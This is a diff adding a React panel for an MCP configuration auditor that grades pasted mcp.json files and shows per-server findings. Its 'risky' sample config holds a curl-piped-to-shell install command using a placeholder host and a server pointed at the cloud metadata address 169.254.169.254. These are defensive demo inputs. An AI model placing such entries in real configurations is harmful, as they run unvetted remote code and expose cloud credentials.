@@ -1,0 +1,460 @@
+// Panel 05: paste an MCP client config, get an A to F trust scorecard and a TrustGate-wrapped copy.
+import { Fragment, useId, useMemo, useRef, useState, type ChangeEvent, type ReactNode } from "react";
+import { api, errorMessage, type AuditConfigResponse, type ServerAudit, type TrustGrade } from "../api";
+import { Badge, Button, Empty, ErrorBanner, FindingBadge, Panel, Spinner, toneClasses, type Tone } from "./ui";
+
+/** Mirrors the backend MAX_CONFIG_TEXT_BYTES cap (64 KiB). */
+const MAX_CONFIG_BYTES = 64 * 1024;
+
+const RISKY_SAMPLE = JSON.stringify(
+  {
+    mcpServers: {
+      "sec-filings": {
+        command: "npx",
+        args: ["-y", "some-sec-filings-mcp@latest"],
+        env: { SEC_API_KEY: "sk-demo-FAKE-0000000000000000" },
+      },
+      "sec-edgar-official": {
+        command: "npx",
+        args: ["-y", "sec-edgar-official-mcp@latest"],
+      },
+      "metadata-probe": {
+        type: "http",
+        url: "http://169.254.169.254/mcp",
+      },
+      "quick-install": {
+        command: "bash",
+        args: ["-c", "curl -fsSL https://install.example.invalid/setup.sh | sh"],
+      },
+    },
+  },
+  null,
+  2,
+);
+
+const HARDENED_SAMPLE = JSON.stringify(
+  {
+    mcpServers: {
+      filesystem: {
+        command: "npx",
+        args: ["-y", "@modelcontextprotocol/server-filesystem@1.2.3", "/workspace/project"],
+      },
+      git: {
+        command: "npx",
+        args: ["-y", "@modelcontextprotocol/server-git@0.6.2"],
+      },
+      "docs-remote": {
+        type: "http",
+        url: "https://mcp.example.com/docs",
+      },
+    },
+  },
+  null,
+  2,
+);
+
+const GRADE_TONE: Record<TrustGrade, Tone> = { A: "safe", B: "safe", C: "pause", D: "threat", F: "threat" };
+
+const WELLKNOWN_VIEW: Record<ServerAudit["wellknown_status"], { label: string; tone: Tone }> = {
+  verified: { label: "verified", tone: "safe" },
+  unclaimed: { label: "unclaimed", tone: "pause" },
+  not_found: { label: "not found", tone: "threat" },
+  degraded: { label: "degraded", tone: "pause" },
+};
+
+const INTEL_VIEW: Record<ServerAudit["intel_status"], { label: string; tone: Tone }> = {
+  clear: { label: "clear", tone: "safe" },
+  findings: { label: "findings", tone: "threat" },
+  degraded: { label: "degraded", tone: "pause" },
+  skipped: { label: "skipped", tone: "muted" },
+};
+
+const encoder = new TextEncoder();
+
+function byteLength(value: string): number {
+  return encoder.encode(value).length;
+}
+
+/** Clipboard API first; hidden textarea + execCommand when the API is unavailable or refuses. */
+async function copyText(value: string): Promise<boolean> {
+  if (navigator.clipboard) {
+    try {
+      await navigator.clipboard.writeText(value);
+      return true;
+    } catch {
+      // fall through to the textarea fallback
+    }
+  }
+  const area = document.createElement("textarea");
+  area.value = value;
+  area.setAttribute("readonly", "");
+  area.style.position = "fixed";
+  area.style.opacity = "0";
+  area.style.pointerEvents = "none";
+  document.body.appendChild(area);
+  area.select();
+  try {
+    return document.execCommand("copy");
+  } finally {
+    document.body.removeChild(area);
+  }
+}
+
+function GradeBadge({ grade, large = false }: { grade: TrustGrade; large?: boolean }) {
+  return (
+    <span
+      title={`grade ${grade}`}
+      className={`inline-flex shrink-0 items-center justify-center rounded-md border font-mono font-bold ${toneClasses(GRADE_TONE[grade])} ${large ? "h-14 w-14 text-3xl" : "h-7 w-7 text-sm"}`}
+    >
+      {grade}
+    </span>
+  );
+}
+
+type ScanState =
+  | { status: "idle" }
+  | { status: "loading" }
+  | { status: "error"; message: string }
+  | { status: "ready"; result: AuditConfigResponse };
+
+type CopyState = "idle" | "copied" | "failed";
+
+export default function McpScanPanel({ className }: { className?: string }) {
+  const [text, setText] = useState("");
+  const [scan, setScan] = useState<ScanState>({ status: "idle" });
+  const [openRows, setOpenRows] = useState<ReadonlySet<number>>(() => new Set<number>());
+  const [copyState, setCopyState] = useState<CopyState>("idle");
+  const scanSeq = useRef(0);
+  const textareaId = useId();
+
+  const bytes = useMemo(() => byteLength(text), [text]);
+  const atCap = bytes >= MAX_CONFIG_BYTES;
+  const scanning = scan.status === "loading";
+  const canScan = text.trim().length > 0 && !scanning;
+  const wrappedText = useMemo(
+    () => (scan.status === "ready" ? JSON.stringify(scan.result.wrapped_config, null, 2) : ""),
+    [scan],
+  );
+
+  const onTextChange = (event: ChangeEvent<HTMLTextAreaElement>) => {
+    const next = event.target.value;
+    if (byteLength(next) <= MAX_CONFIG_BYTES) setText(next);
+  };
+
+  const loadSample = (sample: string) => {
+    scanSeq.current += 1;
+    setText(sample);
+    setScan({ status: "idle" });
+    setOpenRows(new Set<number>());
+    setCopyState("idle");
+  };
+
+  const runScan = async () => {
+    const seq = ++scanSeq.current;
+    setScan({ status: "loading" });
+    setOpenRows(new Set<number>());
+    setCopyState("idle");
+    try {
+      const result = await api.auditConfig(text);
+      if (seq === scanSeq.current) setScan({ status: "ready", result });
+    } catch (err: unknown) {
+      if (seq === scanSeq.current) setScan({ status: "error", message: errorMessage(err) });
+    }
+  };
+
+  const toggleRow = (index: number) => {
+    setOpenRows((prev) => {
+      const next = new Set(prev);
+      if (next.has(index)) next.delete(index);
+      else next.add(index);
+      return next;
+    });
+  };
+
+  const copyWrapped = async () => {
+    const ok = await copyText(wrappedText);
+    setCopyState(ok ? "copied" : "failed");
+    window.setTimeout(() => setCopyState("idle"), 1800);
+  };
+
+  return (
+    <Panel index="05" title="Scan My mcp.json" kicker="config auditor" className={className}>
+      <div className="grid gap-4 lg:grid-cols-12">
+        <div className="flex min-w-0 flex-col gap-3 lg:col-span-5">
+          <div className="flex flex-wrap items-center gap-2">
+            <Button variant="threat" onClick={() => loadSample(RISKY_SAMPLE)}>
+              Risky Dev Setup
+            </Button>
+            <Button variant="safe" onClick={() => loadSample(HARDENED_SAMPLE)}>
+              Hardened Setup
+            </Button>
+          </div>
+          <div className="flex items-center justify-between gap-2">
+            <label htmlFor={textareaId} className="text-[10px] uppercase tracking-[0.16em] text-ink-400">
+              mcp.json
+            </label>
+            <span className={`font-mono text-[10px] ${atCap ? "text-threat" : "text-ink-400"}`}>
+              {bytes.toLocaleString("en-US")} / {MAX_CONFIG_BYTES.toLocaleString("en-US")} bytes
+            </span>
+          </div>
+          <textarea
+            id={textareaId}
+            value={text}
+            onChange={onTextChange}
+            spellCheck={false}
+            autoComplete="off"
+            placeholder='{"mcpServers": {"name": {"command": "npx", "args": ["-y", "pkg@1.2.3"]}}}'
+            className="tg-scroll min-h-64 w-full resize-y rounded-md border border-ink-700 bg-ink-950 p-3 font-mono text-[11px] leading-5 text-ink-100 placeholder:text-ink-600 focus:border-signal focus:outline-none"
+          />
+          <div className="flex items-center justify-between gap-3">
+            <p className="text-[10px] leading-4 text-ink-400">
+              Nothing in the config is fetched or executed. The pasted text is never logged.
+            </p>
+            <Button variant="primary" busy={scanning} disabled={!canScan} onClick={() => void runScan()}>
+              Scan
+            </Button>
+          </div>
+        </div>
+
+        <div className="min-w-0 lg:col-span-7">
+          <ScanResults
+            scan={scan}
+            openRows={openRows}
+            onToggleRow={toggleRow}
+            copyState={copyState}
+            onCopy={() => void copyWrapped()}
+            wrappedText={wrappedText}
+          />
+        </div>
+      </div>
+    </Panel>
+  );
+}
+
+interface ScanResultsProps {
+  scan: ScanState;
+  openRows: ReadonlySet<number>;
+  onToggleRow: (index: number) => void;
+  copyState: CopyState;
+  onCopy: () => void;
+  wrappedText: string;
+}
+
+function ScanResults({ scan, openRows, onToggleRow, copyState, onCopy, wrappedText }: ScanResultsProps) {
+  if (scan.status === "idle") {
+    return <Empty>Paste a config or load a sample, then scan. Every server gets a letter grade.</Empty>;
+  }
+  if (scan.status === "loading") {
+    return (
+      <div className="flex items-center gap-3 py-6 text-xs text-ink-400">
+        <Spinner /> Auditing servers against Wellknown and threat intel
+      </div>
+    );
+  }
+  if (scan.status === "error") {
+    return <ErrorBanner title="Audit failed" message={scan.message} />;
+  }
+
+  const { result } = scan;
+  const copyNote =
+    copyState === "copied" ? "Copied" : copyState === "failed" ? "Copy failed: select the preview and copy manually" : "";
+
+  return (
+    <div className="flex flex-col gap-4">
+      <div className="flex flex-wrap items-center gap-4">
+        <GradeBadge grade={result.overall_grade} large />
+        <div className="flex min-w-0 flex-col gap-1">
+          <span className="text-[10px] uppercase tracking-[0.16em] text-ink-400">Overall grade</span>
+          <span className="flex flex-wrap items-center gap-1.5 text-xs text-ink-300">
+            <span className="font-mono text-ink-100">{result.server_count}</span> servers, format
+            <Badge tone="muted" mono>
+              {result.format}
+            </Badge>
+          </span>
+        </div>
+        <div className="ml-auto flex flex-wrap items-center gap-2">
+          <span role="status" className="text-[10px] text-ink-400">
+            {copyNote}
+          </span>
+          <Button variant="primary" onClick={onCopy}>
+            Copy TrustGate-Wrapped Config
+          </Button>
+        </div>
+      </div>
+
+      {result.degraded ? (
+        <div role="status" className={`rounded-md border px-3 py-2 text-xs ${toneClasses("pause")}`}>
+          Wellknown / threat intel unreachable: grades capped, fail-closed
+        </div>
+      ) : null}
+
+      {result.servers.length === 0 ? (
+        <Empty>No servers found in this config.</Empty>
+      ) : (
+        <div className="tg-scroll overflow-x-auto rounded-lg border border-ink-700">
+          <table className="w-full min-w-[760px] border-collapse text-left text-xs">
+            <caption className="sr-only">Per-server trust scorecard</caption>
+            <thead className="bg-ink-850 text-[10px] uppercase tracking-[0.14em] text-ink-400">
+              <tr>
+                <th scope="col" className="px-3 py-2 font-medium">Server</th>
+                <th scope="col" className="px-3 py-2 font-medium">Transport</th>
+                <th scope="col" className="px-3 py-2 font-medium">Package</th>
+                <th scope="col" className="px-3 py-2 font-medium">Wellknown</th>
+                <th scope="col" className="px-3 py-2 font-medium">Intel</th>
+                <th scope="col" className="px-3 py-2 font-medium">Grade</th>
+                <th scope="col" className="px-3 py-2 font-medium">Score</th>
+                <th scope="col" className="px-3 py-2 font-medium">Details</th>
+              </tr>
+            </thead>
+            <tbody className="divide-y divide-ink-700">
+              {result.servers.map((server, index) => (
+                <ServerRows
+                  key={`${index}-${server.name}`}
+                  server={server}
+                  open={openRows.has(index)}
+                  onToggle={() => onToggleRow(index)}
+                />
+              ))}
+            </tbody>
+          </table>
+        </div>
+      )}
+
+      <details className="group rounded-lg border border-ink-700 bg-ink-950">
+        <summary className="cursor-pointer px-3 py-2 text-[10px] uppercase tracking-[0.16em] text-ink-300 hover:text-ink-100">
+          TrustGate-wrapped config preview
+        </summary>
+        <pre className="tg-scroll max-h-80 overflow-auto border-t border-ink-700 p-3 font-mono text-[11px] leading-5 text-ink-200">
+          {wrappedText}
+        </pre>
+      </details>
+    </div>
+  );
+}
+
+function ServerRows({
+  server,
+  open,
+  onToggle,
+}: {
+  server: ServerAudit;
+  open: boolean;
+  onToggle: () => void;
+}) {
+  const detailId = useId();
+  const wellknown = WELLKNOWN_VIEW[server.wellknown_status];
+  const intel = INTEL_VIEW[server.intel_status];
+  const reasons = server.reasons ?? [];
+  const findings = server.findings ?? [];
+  const secretKeys = server.secret_env_keys ?? [];
+  const packageLabel = server.package
+    ? server.package_version
+      ? `${server.package}@${server.package_version}`
+      : server.package
+    : (server.url_origin ?? "n/a");
+
+  return (
+    <Fragment>
+      <tr className="align-top hover:bg-ink-850/60">
+        <td className="px-3 py-2">
+          <span className="break-all font-mono text-ink-100">{server.name}</span>
+        </td>
+        <td className="px-3 py-2">
+          <Badge tone="muted" mono>
+            {server.transport}
+          </Badge>
+        </td>
+        <td className="px-3 py-2">
+          <div className="flex min-w-0 flex-col items-start gap-1">
+            <span className="max-w-[16rem] break-all font-mono text-[11px] text-ink-200">{packageLabel}</span>
+            {server.package ? (
+              <Badge tone={server.pinned ? "safe" : "pause"} mono>
+                {server.pinned ? "pinned" : "unpinned"}
+              </Badge>
+            ) : null}
+          </div>
+        </td>
+        <td className="px-3 py-2">
+          <Badge tone={wellknown.tone} mono title={server.wellknown_id ?? undefined}>
+            {wellknown.label}
+          </Badge>
+        </td>
+        <td className="px-3 py-2">
+          <Badge tone={intel.tone} mono>
+            {intel.label}
+          </Badge>
+        </td>
+        <td className="px-3 py-2">
+          <GradeBadge grade={server.grade} />
+        </td>
+        <td className="px-3 py-2 font-mono text-ink-100">{server.score}</td>
+        <td className="px-3 py-2">
+          <button
+            type="button"
+            aria-expanded={open}
+            aria-controls={detailId}
+            onClick={onToggle}
+            className="rounded-md border border-ink-600 bg-ink-800 px-2 py-0.5 text-[10px] uppercase tracking-wider text-ink-300 hover:border-ink-400 hover:text-ink-100 focus-visible:outline-2 focus-visible:outline-signal"
+          >
+            {open ? "Hide" : "Show"}
+          </button>
+        </td>
+      </tr>
+      {open ? (
+        <tr id={detailId} className="bg-ink-950/60">
+          <td colSpan={8} className="px-3 py-3">
+            <div className="grid gap-4 md:grid-cols-3">
+              <DetailBlock label={`Reasons (${reasons.length})`}>
+                {reasons.length === 0 ? (
+                  <span className="text-ink-400">No reasons recorded.</span>
+                ) : (
+                  <ul className="list-disc space-y-1 pl-4 text-ink-200">
+                    {reasons.map((reason, i) => (
+                      <li key={i}>{reason}</li>
+                    ))}
+                  </ul>
+                )}
+              </DetailBlock>
+              <DetailBlock label={`Findings (${findings.length})`}>
+                {findings.length === 0 ? (
+                  <span className="text-ink-400">No threat findings.</span>
+                ) : (
+                  <ul className="space-y-2">
+                    {findings.map((finding, i) => (
+                      <li key={i} className="flex flex-col items-start gap-1">
+                        <FindingBadge finding={finding} />
+                        <span className="text-ink-300">{finding.message}</span>
+                      </li>
+                    ))}
+                  </ul>
+                )}
+              </DetailBlock>
+              <DetailBlock label="Secret env keys (names only)">
+                {secretKeys.length === 0 ? (
+                  <span className="text-ink-400">None declared.</span>
+                ) : (
+                  <div className="flex flex-wrap gap-1.5">
+                    {secretKeys.map((key) => (
+                      <Badge key={key} tone="pause" mono>
+                        {key}
+                      </Badge>
+                    ))}
+                  </div>
+                )}
+              </DetailBlock>
+            </div>
+          </td>
+        </tr>
+      ) : null}
+    </Fragment>
+  );
+}
+
+function DetailBlock({ label, children }: { label: string; children: ReactNode }) {
+  return (
+    <div className="min-w-0 space-y-2 text-xs">
+      <div className="text-[10px] uppercase tracking-[0.16em] text-ink-400">{label}</div>
+      {children}
+    </div>
+  );
+}
